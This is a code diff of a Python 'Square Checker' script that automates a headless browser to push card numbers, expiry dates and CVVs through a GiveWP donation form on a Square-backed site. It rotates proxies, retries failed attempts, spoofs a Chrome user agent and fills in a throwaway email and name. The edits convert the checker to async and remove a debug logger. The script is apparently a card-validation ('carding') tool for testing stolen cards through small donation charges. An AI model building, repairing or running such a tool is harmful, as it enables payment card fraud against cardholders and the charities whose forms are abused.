@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  test_square.py — Square Checker (working version)
+#  test_square.py — Square Checker (async, working)
 # ============================================================
 
 import asyncio
@@ -65,10 +65,6 @@ class GiveWPSquareChecker:
         self.debug = debug
         self.ua = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                    "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
-
-    def _log(self, msg):
-        if self.debug:
-            print(f"[SQ] {msg}", flush=True)
 
     async def _submit_async(self, card_number, exp_month, exp_year, cvv,
                              email="wafabro657@gmail.com", first_name="Brop", last_name="Wafa",
@@ -218,7 +214,6 @@ class GiveWPSquareChecker:
                             await btn.click(timeout=10000); break
                     except Exception: continue
 
-                # بعد الضغط على الزر، انتظر حتى 18 ثانية (كان 20 ثانية)
                 for i in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
@@ -409,7 +404,7 @@ class GiveWPSquareChecker:
             finally:
                 await browser.close()
 
-    def check_card(self, ccx):
+    async def check_card(self, ccx):
         t0 = time.time()
         if not HAS_PLAYWRIGHT:
             return {"ok": False, "status": "ERROR", "message": "playwright not installed",
@@ -420,10 +415,7 @@ class GiveWPSquareChecker:
                     "card": ccx, "elapsed": 0.0}
         cn, em, ey, cv = (p.strip() for p in parts[:4])
         try:
-            loop = asyncio.new_event_loop()
-            asyncio.set_event_loop(loop)
-            result = loop.run_until_complete(self._submit_async(cn, em, ey, cv))
-            loop.close()
+            result = await self._submit_async(cn, em, ey, cv)
         except Exception as e:
             return {"ok": False, "status": "ERROR",
                     "message": f"exception: {str(e)[:150]}", "card": ccx,
@@ -440,7 +432,7 @@ async def check_square_card_with_retry(card_full, retries=3):
         print(f"\n[Attempt {attempt+1}/{retries}] Proxy: {proxy['host'] if proxy else 'none'}", flush=True)
         try:
             gw = GiveWPSquareChecker(SQUARE_URL, headless=True, proxy=proxy)
-            result = gw.check_card(card_full)  # ← sync مش async
+            result = await gw.check_card(card_full)
             last_result = result
             status = result.get("status", "ERROR")
             msg = result.get("message", "")
